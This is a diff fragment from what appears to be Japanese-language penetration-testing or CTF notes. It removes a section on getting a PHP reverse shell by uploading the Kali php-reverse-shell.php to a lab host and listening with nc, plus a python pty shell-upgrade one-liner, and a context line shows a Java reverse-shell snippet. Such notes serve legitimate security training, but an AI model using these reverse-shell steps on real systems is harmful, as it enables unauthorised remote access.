@@ -247,23 +247,6 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 ```
 
 
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
-
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
-
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
-
-### 使いやすいシェル
-
-```
-python3 -c'import pty;pty.spawn("/bin/bash")'
-```
-
 ## 管理者権限を取得
 
 ### LinPEAS
